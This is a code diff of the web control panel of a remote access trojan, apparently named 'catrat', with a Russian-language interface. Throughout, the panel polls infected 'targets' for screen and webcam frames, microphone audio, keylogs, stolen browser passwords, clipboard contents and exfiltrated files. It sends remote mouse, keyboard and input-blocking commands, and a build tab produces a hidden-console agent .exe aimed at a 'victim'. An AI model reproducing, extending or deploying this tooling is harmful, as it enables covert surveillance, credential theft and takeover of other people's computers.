-            <input id="fsFolderUploadInput" type="file" />
-            <button id="btnFsUpload" class="primary">Загрузить сюда</button>
-          </div>
-          <div id="fsPathBar" class="ok-msg">Текущий путь: диски</div>
-          <div id="fsListBox" class="square-out">Выберите юзера для загрузки дисков и файлов.</div>
-          <div class="box" style="margin-top:10px; margin-bottom:0;">
-            <div class="box-head">Предпросмотр текста</div>
-            <pre id="fsPreviewBox"
-              style="margin:0; max-height:180px; overflow:auto; white-space:pre-wrap; color:var(--muted);">Выберите текстовый файл и нажмите «Текст».</pre>
-          </div>
+      <!-- 10. Панель / Админка -->
+      <section id="tab-admin" class="card">
+        <div class="card-title">АДМИНКА — Регистрация и список аккаунтов</div>
+        <input id="regLogin" type="text" placeholder="Логин пользователя" autocomplete="off" />
+        <input id="regPass" type="password" placeholder="Пароль пользователя" autocomplete="off" />
+        <button id="regBtn" class="primary">Регнуть</button>
+        <div id="regMsg" class="ok-msg"></div>
+        <div id="regErr" class="err"></div>
+
+        <table>
+          <thead>
+            <tr>
+              <th>Логин</th>
+              <th>Пароль</th>
+              <th>Статус</th>
+            </tr>
+          </thead>
+          <tbody id="usersTableBody"></tbody>
+        </table>
+      </section>
+
+      <!-- 11. Билд -->
+      <section id="tab-build" class="card">
+        <div class="card-title">12. Билд (привязка к аккаунту по логину и паролю)</div>
+        <input id="buildKeyInput" type="text" placeholder="Ключ / имя сборки (например 89587 или 3)" value="3" />
+        <input id="buildLoginInput" type="text" placeholder="Логин аккаунта" />
+        <input id="buildPassInput" type="password" placeholder="Пароль аккаунта" />
+        <input id="buildServerUrlInput" type="text" placeholder="Адрес сайта (например https://...onrender.com или http://localhost:3000)" />
+        <label class="check-row">
+          <input id="buildNoConsoleCheck" type="checkbox" checked />
+          <span>noconsole (скрыть окно консоли при запуске агента)</span>
+        </label>
+        <div class="row-flex">
+          <button id="buildExeBtn" class="primary">Собрать и скачать .exe</button>
+          <button id="downloadPyBtn">Скачать готовый .py</button>
         </div>
+        <div id="buildStatusText" class="ok-msg"></div>
+        <div id="buildErrText" class="err"></div>
+      </section>
 
-        <!-- 10. Панель -->
-        <div id="tPanel" class="box tab-box hidden">
-          <div class="box-head">10. Уведомления, журнал и пресеты панели</div>
-          <label style="display:flex; align-items:center; gap:8px; color:var(--muted);">
-            <input id="chkNotifyOnline" type="checkbox" checked style="width:auto; margin:0;" />
-            <span>Уведомлять при входе и выходе ПК в сеть</span>
-          </label>
-          <div class="grid-3" style="margin-top:10px;">
-            <button id="btnPresetFast" class="primary">Пресет: Быстрый стрим (35%, 60 FPS)</button>
-            <button id="btnPresetStealth">Пресет: Скрытный (35%, 3 FPS)</button>
-            <button id="btnClearEvents">Очистить журнал</button>
-          </div>
-          <div id="panelEventsBox" class="square-out">Журнал событий панели пуст...</div>
-        </div>
-
-        <!-- 11. Билд -->
-        <div id="tBuild" class="box tab-box hidden">
-          <div class="box-head">11. Билд (Привязка к аккаунту по логину и паролю)</div>
-          <input id="buildKey" type="text" placeholder="Имя / ключ сборки (например: 123)" />
-          <input id="buildAccLogin" type="text" placeholder="Логин аккаунта (автозаполняется из входа)" />
-          <input id="buildAccPass" type="password" placeholder="Пароль аккаунта (автозаполняется из входа)" />
-          <input id="wsEndpoint" type="text" placeholder="Адрес сайта (оставьте пустым — возьмётся сам адрес сайта)" />
-          <label style="display:flex; align-items:center; gap:8px; margin-top:10px; color:var(--muted);">
-            <input id="stealthChk" type="checkbox" checked style="width:auto; margin:0;" />
-            <span>noconsole не выключайте обход ратки жертве будет быстрее</span>
-          </label>
-          <button id="btnBuild" class="primary">Собрать и скачать .exe</button>
-          <div id="buildStatus" class="ok-msg"></div>
-        </div>
-
-        <!-- 12. Ошибки -->
-        <div id="tErrors" class="box tab-box hidden">
-          <div class="box-head">12. Ошибки, озвучка и звуки (на ПК юзера)</div>
-          <select id="errTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-
-          <div class="box" style="margin-top:10px; margin-bottom:10px;">
-            <div class="box-head">Окно сообщения / ошибки</div>
-            <div class="grid-2">
-              <select id="errType" style="margin-top:0;">
-                <option value="error">Ошибка</option>
-                <option value="warning">Предупреждение</option>
-                <option value="info">Информация</option>
-              </select>
-              <input id="errTitle" type="text" placeholder="Заголовок (например: System Error)" style="margin-top:0;" />
-            </div>
-            <input id="errText" type="text" placeholder="Текст окна" />
-            <input id="errCount" type="number" min="1" max="100" value="1" placeholder="Сколько раз (1-100)" />
-            <button id="btnTriggerErr" class="primary">Вызвать ошибку</button>
-          </div>
-
-          <div class="box" style="margin-top:10px; margin-bottom:10px;">
-            <div class="box-head">Озвучка текста (Speak)</div>
-            <input id="speakTextInput" type="text" placeholder="Текст для озвучки на ПК" />
-            <input id="speakCount" type="number" min="1" max="100" value="1" placeholder="Сколько раз (1-100)" />
-            <button id="btnSpeak" class="primary">Speak</button>
-          </div>
-
-          <div class="box" style="margin-top:10px; margin-bottom:0;">
-            <div class="box-head">Системные звуки</div>
-            <div class="grid-2">
-              <select id="soundType" style="margin-top:0;">
-                <option value="error">Ошибка</option>
-                <option value="question">Вопрос</option>
-                <option value="warning">Предупреждение</option>
-                <option value="info">Информация</option>
-                <option value="asterisk">Звуковой сигнал</option>
-              </select>
-              <input id="soundCount" type="number" min="1" max="100" value="1" placeholder="Сколько раз (1-100)" />
-            </div>
-            <button id="btnPlaySound" class="primary">Звуки</button>
-          </div>
-
-          <div id="errStatusMsg" class="ok-msg"></div>
-        </div>
-
-        <!-- Админка -->
-        <div id="tAdmin" class="box tab-box hidden">
-          <div class="box-head">Админка</div>
-          <div class="grid-2">
-            <input id="regLogin" type="text" placeholder="Логин пользователя" style="margin-top:0;" />
-            <input id="regPass" type="password" placeholder="Пароль пользователя" style="margin-top:0;" />
-          </div>
-          <button id="btnReg" class="primary">Регнуть</button>
-          <table>
-            <thead>
-              <tr>
-                <th>Логин</th>
-                <th>Пароль</th>
-                <th>Статус</th>
-                <th>Текст блокировки</th>
-                <th>Управление</th>
-              </tr>
-            </thead>
-            <tbody id="usersBody"></tbody>
-          </table>
-        </div>
-      </div>
-    </div>
+      <!-- 12. Ошибки -->
+      <section id="tab-errors" class="card">
+        <div class="card-title">11. Логи и ошибки</div>
+        <button id="clearLogsBtn">Очистить логи</button>
+        <div id="logsBox" class="log-box"></div>
+      </section>
+    </main>
   </div>
 
   <script>
-    const USERS_KEY = "cs2_rat_users_v1";
-    const SESSION_KEY = "cs2_rat_session_v1";
+    const SESSION_KEY = "catrat_session_v1";
+    const LOCAL_USERS_KEY = "catrat_admin_users_v1";
 
-    (function initSplash() {
-      const splash = document.getElementById("splashScreen");
-      if (!splash) return;
-      setTimeout(() => {
-        splash.classList.add("fade-out");
-        setTimeout(() => splash.remove(), 950);
-      }, 550);
-    })();
-
-    function getUsers() {
-      const raw = localStorage.getItem(USERS_KEY);
-      if (!raw) {
-        const init = [{ login: "admin", password: "firdavs2014", banned: false, banText: "" }];
-        localStorage.setItem(USERS_KEY, JSON.stringify(init));
-        return init;
-      }
-      return JSON.parse(raw);
-    }
-
-    function setUsers(list) {
-      localStorage.setItem(USERS_KEY, JSON.stringify(list));
-    }
-
-    let session = null;
+    let currentSession = { login: "", password: "" };
     let pollTimer = null;
-    let targets = [];
-    let knownTargetIds = new Set();
-    let panelEvents = [];
-    let rotated = false;
-    let immortal = false;
-    let taskmgrDisabled = false;
-    let monitorOff = false;
-    let camActive = false;
-    let audioPcActive = false;
-    let audioMicActive = false;
-    let pcCtrlActive = false;
-    let lastPointerNorm = { x: 0.5, y: 0.5 };
-    let lastMoveSentAt = 0;
-    let lastWheelSentAt = 0;
-    let klLogs = [];
-    let activeWatchId = "";
-    let lastStartedWatchId = "";
-    let currentFsPath = "";
-    let currentFsParent = "";
-    let lastFsEntries = [];
-    let audioCtx = null;
-    let nextAudioPlayTime = 0;
-    let isDrawingFrame = false;
-    let pendingFrameDataUrl = "";
-    let rafId = null;
 
-    const canvas = document.getElementById("liveCanvas");
-    const ctx = canvas.getContext("2d", { alpha: false, desynchronized: true });
-
-    function setAudioStatus(text) {
-      const aMsg = document.getElementById("audioStatusMsg");
-      if (!aMsg) return;
-      aMsg.classList.remove("hidden");
-      aMsg.textContent = text;
-    }
-
-    function pushPanelEvent(text) {
-      const stamp = new Date().toLocaleTimeString();
-      panelEvents.unshift(`[${stamp}] ${text}`);
-      if (panelEvents.length > 150) panelEvents.length = 150;
-      const box = document.getElementById("panelEventsBox");
-      if (box) box.innerHTML = `<pre style="margin:0; white-space:pre-wrap;">${escapeHtml(panelEvents.join("\n"))}</pre>`;
-    }
-
-    function showToast(text) {
-      pushPanelEvent(text);
-      const notifyEnabled = document.getElementById("chkNotifyOnline");
-      if (notifyEnabled && !notifyEnabled.checked) return;
+    function showToast(msg) {
       const box = document.getElementById("toastBox");
-      if (!box) return;
       const el = document.createElement("div");
       el.className = "toast-item";
-      el.textContent = text;
+      el.textContent = msg;
       box.appendChild(el);
-      setTimeout(() => el.remove(), 4000);
+      setTimeout(() => el.remove(), 3500);
     }
 
-    function clearCanvas() {
-      ctx.fillStyle = "#050608";
-      ctx.fillRect(0, 0, canvas.width, canvas.height);
+    function appendLog(text) {
+      const logsBox = document.getElementById("logsBox");
+      const ts = new Date().toLocaleTimeString();
+      logsBox.textContent += `[${ts}] ${text}\n`;
+      logsBox.scrollTop = logsBox.scrollHeight;
     }
 
-    async function drawSingleFrame(dataUrl) {
-      if (!dataUrl || typeof dataUrl !== "string") return;
+    function loadLocalUsersDisplay() {
+      let list = [];
       try {
-        const res = await fetch(dataUrl);
-        const blob = await res.blob();
-        if (typeof createImageBitmap === "function") {
-          const bmp = await createImageBitmap(blob);
-          if (canvas.width !== bmp.width || canvas.height !== bmp.height) {
-            canvas.width = bmp.width || 960;
-            canvas.height = bmp.height || 540;
-          }
-          ctx.drawImage(bmp, 0, 0, canvas.width, canvas.height);
-          bmp.close();
-        } else {
-          await new Promise((resolve) => {
-            const img = new Image();
-            img.onload = () => {
-              if (canvas.width !== img.naturalWidth || canvas.height !== img.naturalHeight) {
-                canvas.width = img.naturalWidth || 960;
-                canvas.height = img.naturalHeight || 540;
-              }
-              ctx.drawImage(img, 0, 0, canvas.width, canvas.height);
-              resolve();
-            };
-            img.onerror = resolve;
-            img.src = dataUrl;
-          });
-        }
-      } catch (e) {}
+        list = JSON.parse(localStorage.getItem(LOCAL_USERS_KEY) || "[]");
+      } catch (e) {
+        list = [];
+      }
+      if (!Array.isArray(list) || list.length === 0) {
+        list = [{ login: "admin", password: "••••••••••", status: "Активен" }];
+      }
+      const tbody = document.getElementById("usersTableBody");
+      tbody.innerHTML = "";
+      for (const u of list) {
+        const tr = document.createElement("tr");
+        tr.innerHTML = `<td>${escapeHtml(u.login)}</td><td>${escapeHtml(u.password || "••••••")}</td><td>${escapeHtml(u.status || "Активен")}</td>`;
+        tbody.appendChild(tr);
+      }
     }
 
-    function pumpFrameLoop() {
-      if (!pendingFrameDataUrl) {
-        isDrawingFrame = false;
-        rafId = null;
-        return;
+    function saveLocalUserDisplay(login, password) {
+      let list = [];
+      try {
+        list = JSON.parse(localStorage.getItem(LOCAL_USERS_KEY) || "[]");
+      } catch (e) {
+        list = [];
       }
-      const nextUrl = pendingFrameDataUrl;
-      pendingFrameDataUrl = "";
-      rafId = requestAnimationFrame(async () => {
-        await drawSingleFrame(nextUrl);
-        pumpFrameLoop();
-      });
-    }
-
-    function renderDataUrlToCanvas(dataUrl) {
-      if (!dataUrl || typeof dataUrl !== "string") return;
-      pendingFrameDataUrl = dataUrl;
-      if (!isDrawingFrame) {
-        isDrawingFrame = true;
-        pumpFrameLoop();
+      if (!Array.isArray(list)) list = [];
+      const exists = list.some((x) => String(x.login).toLowerCase() === String(login).toLowerCase());
+      if (!exists) {
+        list.push({ login, password, status: "Активен" });
+        localStorage.setItem(LOCAL_USERS_KEY, JSON.stringify(list));
       }
+      loadLocalUsersDisplay();
     }
 
     function escapeHtml(s) {
-      return String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+      return String(s || "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
     }
 
-    function triggerDownloadB64(name, b64) {
-      const bin = atob(b64);
-      const arr = new Uint8Array(bin.length);
-      for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
-      const blob = new Blob([arr], { type: "application/octet-stream" });
-      const url = URL.createObjectURL(blob);
-      const a = document.createElement("a");
-      a.href = url;
-      a.download = name || "file.bin";
-      document.body.appendChild(a);
-      a.click();
-      a.remove();
-      URL.revokeObjectURL(url);
+    function getSelectedTarget() {
+      return document.getElementById("targetSelect").value || "";
     }
 
-    function triggerDownloadText(name, text) {
-      const blob = new Blob([text], { type: "text/plain;charset=utf-8" });
-      const url = URL.createObjectURL(blob);
-      const a = document.createElement("a");
-      a.href = url;
-      a.download = name || "agent.py";
-      document.body.appendChild(a);
-      a.click();
-      a.remove();
-      URL.revokeObjectURL(url);
-    }
-
-    async function ensureAudioContext() {
-      if (!audioCtx) {
-        const AC = window.AudioContext || window.webkitAudioContext;
-        if (!AC) {
-          setAudioStatus("Браузер не поддерживает Web Audio API.");
-          return null;
-        }
-        audioCtx = new AC({ latencyHint: "interactive" });
+    async function sendCommand(action, payload = {}) {
+      const targetId = getSelectedTarget();
+      if (!targetId) {
+        showToast("Сначала выберите ПК в списке сверху");
+        return;
       }
-      if (audioCtx.state === "suspended") {
-        try {
-          await audioCtx.resume();
-        } catch (e) {}
-      }
-      if (nextAudioPlayTime < audioCtx.currentTime) {
-        nextAudioPlayTime = audioCtx.currentTime + 0.02;
-      }
-      return audioCtx;
-    }
-
-    function resetAudioTimeline() {
-      if (audioCtx) {
-        nextAudioPlayTime = audioCtx.currentTime + 0.02;
-      } else {
-        nextAudioPlayTime = 0;
-      }
-    }
-
-    async function playPcmChunk(audioObj, sourceLabel) {
-      if (!audioObj || !audioObj.pcm16) return;
       try {
-        const ctxAudio = await ensureAudioContext();
-        if (!ctxAudio) return;
-        const bin = atob(audioObj.pcm16);
-        const samplesCount = Math.floor(bin.length / 2);
-        if (!samplesCount) return;
-        const view = new DataView(new ArrayBuffer(samplesCount * 2));
-        for (let i = 0; i < samplesCount * 2; i++) {
-          view.setUint8(i, bin.charCodeAt(i));
+        const res = await fetch("/api/account/command", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            login: currentSession.login,
+            password: currentSession.password,
+            targetId,
+            action,
+            payload
+          })
+        });
+        const data = await res.json();
+        if (!res.ok || !data.ok) {
+          appendLog(`Ошибка команды ${action}: ${data.error || res.status}`);
         }
-        const sr = Math.max(8000, Math.min(96000, Number(audioObj.sr) || 16000));
-        const buf = ctxAudio.createBuffer(1, samplesCount, sr);
-        const ch = buf.getChannelData(0);
-        for (let i = 0; i < samplesCount; i++) {
-          ch[i] = view.getInt16(i * 2, true) / 32768;
-        }
-        const src = ctxAudio.createBufferSource();
-        src.buffer = buf;
-        src.connect(ctxAudio.destination);
-        if (ctxAudio.currentTime - nextAudioPlayTime > 0.35) {
-          nextAudioPlayTime = ctxAudio.currentTime + 0.02;
-        }
-        const startAt = Math.max(ctxAudio.currentTime + 0.005, nextAudioPlayTime);
-        src.start(startAt);
-        nextAudioPlayTime = startAt + buf.duration;
-        setAudioStatus(`${sourceLabel}: идёт воспроизведение (${sr} Гц)`);
       } catch (e) {
-        setAudioStatus(`Ошибка воспроизведения звука: ${e.message || e}`);
+        appendLog(`Ошибка сети при отправке ${action}: ${e.message}`);
       }
     }
 
-    function handleTelemetry(msg) {
-      if (msg.channel === "SCREEN_FRAME" && msg.targetId === activeWatchId && typeof msg.data === "string") {
-        renderDataUrlToCanvas(msg.data);
-      }
-      if (msg.channel === "SNAPSHOT_FRAME" && msg.targetId === activeWatchId && typeof msg.data === "string") {
-        renderDataUrlToCanvas(msg.data);
-        const a = document.createElement("a");
-        a.href = msg.data;
-        a.download = `screenshot_${Date.now()}.jpg`;
-        a.click();
-        pushPanelEvent("Скриншот сохранён");
-      }
-      if (msg.channel === "WEBCAM_FRAME" && msg.targetId === activeWatchId && typeof msg.data === "string") {
-        document.getElementById("camMiniWin").classList.remove("hidden");
-        document.getElementById("camPreviewImg").src = msg.data;
-      }
-      if (msg.channel === "AUDIO_PC" && msg.targetId === activeWatchId && audioPcActive) {
-        playPcmChunk(msg.data, "Звук ПК");
-      }
-      if (msg.channel === "AUDIO_MIC" && msg.targetId === activeWatchId && audioMicActive) {
-        playPcmChunk(msg.data, "Микрофон ПК");
-      }
-      if (msg.channel === "PROCESSES" && Array.isArray(msg.data)) drawProcs(msg.data);
-      if (msg.channel === "IPCONFIG" && typeof msg.data === "string") {
-        document.getElementById("actionSquare").innerHTML = `<pre style="margin:0; white-space:pre-wrap;">${escapeHtml(msg.data)}</pre>`;
-      }
-      if (msg.channel === "SYS_INFO" && typeof msg.data === "string") {
-        document.getElementById("actionSquare").innerHTML = `<pre style="margin:0; white-space:pre-wrap;">${escapeHtml(msg.data)}</pre>`;
-      }
-      if (msg.channel === "CLIP_TEXT" && typeof msg.data === "string") {
-        document.getElementById("clipWriteInput").value = msg.data;
-        document.getElementById("actionSquare").innerHTML = `<pre style="margin:0; white-space:pre-wrap;">Буфер обмена:\n${escapeHtml(msg.data)}</pre>`;
-      }
-      if (msg.channel === "PASSWORDS" && Array.isArray(msg.data)) drawPass(msg.data);
-      if (msg.channel === "KEYLOG" && typeof msg.data === "string") {
-        klLogs.push(msg.data);
-        document.getElementById("klLiveBox").textContent = klLogs.join("");
-      }
-      if (msg.channel === "FS_LIST" && msg.data) {
-        lastFsEntries = msg.data.entries || [];
-        drawFsList(msg.data);
-      }
-      if (msg.channel === "TEXT_PREVIEW" && msg.data) {
-        const box = document.getElementById("fsPreviewBox");
-        box.textContent = msg.data.error ? `Ошибка: ${msg.data.error}` : (msg.data.text || "(пустой файл)");
-      }
-      if (msg.channel === "FILE_DOWNLOAD" && msg.data && msg.data.b64) {
-        triggerDownloadB64(msg.data.name, msg.data.b64);
-      }
-      if (msg.channel === "LOG" && typeof msg.data === "string") {
-        pushPanelEvent(msg.data);
-        document.getElementById("actionSquare").textContent = msg.data;
-        document.getElementById("openFileStatus").textContent = msg.data;
-        document.getElementById("errStatusMsg").textContent = msg.data;
-        setAudioStatus(msg.data);
-      }
-    }
-
-    function getAccountQuery() {
-      const l = encodeURIComponent(session ? session.login : "");
-      const p = encodeURIComponent(session ? session.password : "");
-      return `login=${l}&password=${p}`;
-    }
-
-    async function pollAccountLoop() {
-      if (!session || !session.login) return;
-      const q = getAccountQuery();
+    async function refreshTargets() {
+      if (!currentSession.login || !currentSession.password) return;
       try {
-        const tRes = await fetch(`/api/account/targets?${q}`);
-        if (tRes.ok) {
-          const tData = await tRes.json();
-          const nextTargets = tData.targets || [];
-          const nextIds = new Set(nextTargets.map((x) => x.id));
-          nextTargets.forEach((t) => {
-            if (!knownTargetIds.has(t.id)) {
-              showToast(`ПК в сети: ${t.name} [${t.key || t.id}]`);
-            }
-          });
-          knownTargetIds.forEach((oldId) => {
-            if (!nextIds.has(oldId)) {
-              showToast(`ПК вышел из сети: ${oldId}`);
-            }
-          });
-          knownTargetIds = nextIds;
-          targets = nextTargets;
-          syncTargets();
+        const q = new URLSearchParams({
+          login: currentSession.login,
+          password: currentSession.password
+        });
+        const res = await fetch(`/api/account/targets?${q.toString()}`);
+        const data = await res.json();
+        const targets = Array.isArray(data.targets) ? data.targets : [];
+        const sel = document.getElementById("targetSelect");
+        const prevVal = sel.value;
+
+        sel.innerHTML = `<option value="">-- Выберите ПК (${targets.length}) --</option>`;
+        for (const t of targets) {
+          const opt = document.createElement("option");
+          opt.value = t.id;
+          opt.textContent = `${t.name || t.id} [${t.key || "no-key"}]`;
+          sel.appendChild(opt);
         }
-        const mRes = await fetch(`/api/account/telemetry?${q}`);
-        if (mRes.ok) {
-          const mData = await mRes.json();
-          const items = mData.items || [];
-          for (const item of items) {
-            handleTelemetry(item);
+
+        if (prevVal && targets.some((t) => t.id === prevVal)) {
+          sel.value = prevVal;
+        } else if (targets.length === 1) {
+          sel.value = targets[0].id;
+        }
+
+        const badge = document.getElementById("connStatus");
+        if (targets.length > 0) {
+          badge.textContent = `Online (${targets.length})`;
+          badge.classList.add("online");
+        } else {
+          badge.textContent = "Disconnect";
+          badge.classList.remove("online");
+        }
+      } catch (e) {}
+    }
+
+    async function pollTelemetry() {
+      if (!currentSession.login || !currentSession.password) return;
+      try {
+        const q = new URLSearchParams({
+          login: currentSession.login,
+          password: currentSession.password
+        });
+        const res = await fetch(`/api/account/telemetry?${q.toString()}`);
+        const data = await res.json();
+        const items = Array.isArray(data.items) ? data.items : [];
+
+        for (const item of items) {
+          if (item.channel === "SCREEN_FRAME" || item.channel === "SNAPSHOT_FRAME" || item.channel === "WEBCAM_FRAME") {
+            if (typeof item.data === "string" && item.data.startsWith("data:image/")) {
+              document.getElementById("liveScreenImg").src = item.data;
+            }
+          } else if (item.channel === "LOG") {
+            appendLog(String(item.data || ""));
+          } else if (item.channel === "SYS_INFO" || item.channel === "IPCONFIG") {
+            document.getElementById("sysInfoBox").textContent = String(item.data || "");
+          } else if (item.channel === "KEYLOG") {
+            const kl = document.getElementById("keylogBox");
+            kl.textContent += String(item.data || "");
+            kl.scrollTop = kl.scrollHeight;
+          } else if (item.channel === "PASSWORDS") {
+            const tbody = document.getElementById("passTableBody");
+            tbody.innerHTML = "";
+            for (const row of (Array.isArray(item.data) ? item.data : [])) {
+              const tr = document.createElement("tr");
+              tr.innerHTML = `<td>${escapeHtml(row.browser)}</td><td>${escapeHtml(row.url)}</td><td>${escapeHtml(row.user)}</td><td>${escapeHtml(row.pass)}</td>`;
+              tbody.appendChild(tr);
+            }
+          } else if (item.channel === "FS_LIST") {
+            const d = item.data || {};
+            document.getElementById("fsPathInput").value = d.path || "";
+            const lines = (d.entries || []).map((e) => `${e.is_dir ? "[DIR]" : "[FILE]"} ${e.name} -> ${e.path}`);
+            document.getElementById("fsBox").textContent = d.error ? `Ошибка: ${d.error}` : (lines.join("\n") || "(пусто)");
+          } else if (item.channel === "FILE_DOWNLOAD" && item.data && item.data.b64) {
+            const link = document.createElement("a");
+            link.href = "data:application/octet-stream;base64," + item.data.b64;
+            link.download = item.data.name || "download.bin";
+            link.click();
           }
         }
       } catch (e) {}
     }
 
-    function sendCmd(targetId, action, payload = {}, silent = false) {
-      if (!targetId) {
-        if (!silent) alert("Сначала выберите юзера в списке.");
-        return Promise.resolve();
+    function openPanelWithSession(login, password) {
+      currentSession = { login, password };
+      localStorage.setItem(SESSION_KEY, JSON.stringify(currentSession));
+
+      document.getElementById("loginView").style.display = "none";
+      document.getElementById("appView").style.display = "flex";
+      document.getElementById("sessionUserLabel").textContent = `Аккаунт: ${login}`;
+
+      if (!document.getElementById("buildLoginInput").value) {
+        document.getElementById("buildLoginInput").value = login;
       }
-      if (!session || !session.login) return Promise.resolve();
-      return fetch("/api/account/command", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          login: session.login,
-          password: session.password,
-          targetId,
-          action,
-          payload
-        })
-      }).catch(() => {});
-    }
-
-    function startPolling() {
-      if (pollTimer) clearTimeout(pollTimer);
-      let busy = false;
-      const tick = async () => {
-        if (busy) return;
-        busy = true;
-        await pollAccountLoop();
-        busy = false;
-        const watchOpen = activeWatchId && !document.getElementById("tWatch").classList.contains("hidden");
-        const mediaOn = watchOpen && (audioPcActive || audioMicActive || camActive);
-        const nextDelay = mediaOn ? 40 : (watchOpen ? 50 : 900);
-        pollTimer = setTimeout(tick, nextDelay);
-      };
-      tick();
-    }
-
-    function selTarget() {
-      return document.getElementById("watchTarget").value;
-    }
-
-    function getTabTarget(selectId) {
-      return document.getElementById(selectId).value;
-    }
-
-    function getCanvasNorm(clientX, clientY) {
-      const rect = canvas.getBoundingClientRect();
-      if (!rect.width || !rect.height) return { x: 0.5, y: 0.5 };
-      const x = Math.min(1, Math.max(0, (clientX - rect.left) / rect.width));
-      const y = Math.min(1, Math.max(0, (clientY - rect.top) / rect.height));
-      return { x: Number(x.toFixed(4)), y: Number(y.toFixed(4)) };
-    }
-
-    function setPcCtrlState(enabled) {
-      pcCtrlActive = enabled;
-      const btn = document.getElementById("btnPcCtrl");
-      const hint = document.getElementById("remoteCtrlHint");
-      btn.classList.toggle("primary", pcCtrlActive);
-      btn.textContent = pcCtrlActive ? "Управлять ПК: ВКЛ" : "Управлять ПК";
-      hint.textContent = pcCtrlActive
-        ? "Режим управления ПК активен: тапай/кликай по экрану, вводи текст или жми клавиши ниже."
-        : "Режим управления ПК выключен. Нажмите «Управлять ПК» для мыши и клавиатуры.";
-      if (!pcCtrlActive) {
-        document.getElementById("chkBlockLocalInput").checked = false;
+      if (!document.getElementById("buildPassInput").value) {
+        document.getElementById("buildPassInput").value = password;
       }
-      if (selTarget()) {
-        sendCmd(selTarget(), "PC_CTRL", { enabled: pcCtrlActive }, true);
+      if (!document.getElementById("buildServerUrlInput").value) {
+        document.getElementById("buildServerUrlInput").value = window.location.origin;
       }
+
+      loadLocalUsersDisplay();
+      refreshTargets();
+      pollTelemetry();
+
+      if (pollTimer) clearInterval(pollTimer);
+      pollTimer = setInterval(() => {
+        refreshTargets();
+        pollTelemetry();
+      }, 1500);
     }
 
-    document.getElementById("chkBlockLocalInput").onchange = (e) => {
-      if (!selTarget()) return;
-      if (!pcCtrlActive && e.target.checked) setPcCtrlState(true);
-      sendCmd(selTarget(), "BLOCK_INPUT", { blocked: e.target.checked }, true);
-    };
+    // Вход на сервер
+    document.getElementById("loginBtn").onclick = async () => {
+      const login = document.getElementById("loginInput").value.trim();
+      const password = document.getElementById("passInput").value;
+      const errEl = document.getElementById("loginErr");
+      errEl.textContent = "";
 
-    canvas.addEventListener("mousemove", (e) => {
-      if (!pcCtrlActive || !selTarget()) return;
-      const now = Date.now();
-      if (now - lastMoveSentAt < 120) return;
-      lastMoveSentAt = now;
-      lastPointerNorm = getCanvasNorm(e.clientX, e.clientY);
-      sendCmd(selTarget(), "MOUSE_MOVE", lastPointerNorm, true);
-    });
-
-    canvas.addEventListener("click", (e) => {
-      if (!pcCtrlActive || !selTarget()) return;
-      lastPointerNorm = getCanvasNorm(e.clientX, e.clientY);
-      sendCmd(selTarget(), "MOUSE_CLICK", { ...lastPointerNorm, button: "left" }, true);
-    });
-
-    canvas.addEventListener("contextmenu", (e) => {
-      if (!pcCtrlActive || !selTarget()) return;
-      e.preventDefault();
-      lastPointerNorm = getCanvasNorm(e.clientX, e.clientY);
-      sendCmd(selTarget(), "MOUSE_RIGHT", lastPointerNorm, true);
-    });
-
-    canvas.addEventListener("wheel", (e) => {
-      if (!pcCtrlActive || !selTarget()) return;
-      e.preventDefault();
-      const now = Date.now();
-      if (now - lastWheelSentAt < 80) return;
-      lastWheelSentAt = now;
-      const deltaY = e.deltaY < 0 ? 120 : -120;
-      sendCmd(selTarget(), "MOUSE_SCROLL", { deltaY }, true);
-    }, { passive: false });
-
-    canvas.addEventListener("touchstart", (e) => {
-      if (!pcCtrlActive || !selTarget() || !e.touches.length) return;
-      const t = e.touches[0];
-      lastPointerNorm = getCanvasNorm(t.clientX, t.clientY);
-      sendCmd(selTarget(), "MOUSE_MOVE", lastPointerNorm, true);
-    }, { passive: true });
-
-    canvas.addEventListener("touchend", (e) => {
-      if (!pcCtrlActive || !selTarget() || !e.changedTouches.length) return;
-      e.preventDefault();
-      const t = e.changedTouches[0];
-      lastPointerNorm = getCanvasNorm(t.clientX, t.clientY);
-      sendCmd(selTarget(), "MOUSE_CLICK", { ...lastPointerNorm, button: "left" }, true);
-    }, { passive: false });
-
-    window.addEventListener("keydown", (e) => {
-      if (!pcCtrlActive || !selTarget()) return;
-      const watchVisible = !document.getElementById("tWatch").classList.contains("hidden");
-      if (!watchVisible) return;
-      const activeTag = document.activeElement ? document.activeElement.tagName.toLowerCase() : "";
-      if (activeTag === "input" || activeTag === "textarea" || activeTag === "select") return;
-      e.preventDefault();
-      sendCmd(selTarget(), "KEY_PRESS", {
-        key: e.key,
-        code: e.code,
-        ctrl: e.ctrlKey,
-        alt: e.altKey,
-        shift: e.shiftKey
-      }, true);
-    });
-
-    function pushStreamCfg() {
-      if (!selTarget()) return;
-      sendCmd(selTarget(), "SCREEN_CFG", {
-        monitor: Number(document.getElementById("streamMon").value),
-        quality: Number(document.getElementById("streamQuality").value),
-        fps: Number(document.getElementById("streamFps").value)
-      }, true);
-    }
-
-    document.getElementById("streamMon").onchange = pushStreamCfg;
-    document.getElementById("streamQuality").onchange = pushStreamCfg;
-    document.getElementById("streamFps").onchange = pushStreamCfg;
-
-    document.getElementById("btnSnapshot").onclick = () => {
-      if (!selTarget()) {
-        alert("Сначала выберите юзера в списке.");
+      if (!login || !password) {
+        errEl.textContent = "Доступ запрещён: введите логин и пароль.";
         return;
       }
-      pushStreamCfg();
-      sendCmd(selTarget(), "SNAPSHOT", {}, true);
-    };
 
-    document.getElementById("btnLeftClick").onclick = () => {
-      if (!pcCtrlActive) setPcCtrlState(true);
-      sendCmd(selTarget(), "MOUSE_CLICK", { ...lastPointerNorm, button: "left" });
-    };
-    document.getElementById("btnRightClick").onclick = () => {
-      if (!pcCtrlActive) setPcCtrlState(true);
-      sendCmd(selTarget(), "MOUSE_RIGHT", lastPointerNorm);
-    };
-    document.getElementById("btnKeyEnter").onclick = () => sendCmd(selTarget(), "KEY_PRESS", { key: "Enter", code: "Enter" });
-    document.getElementById("btnKeyEsc").onclick = () => sendCmd(selTarget(), "KEY_PRESS", { key: "Escape", code: "Escape" });
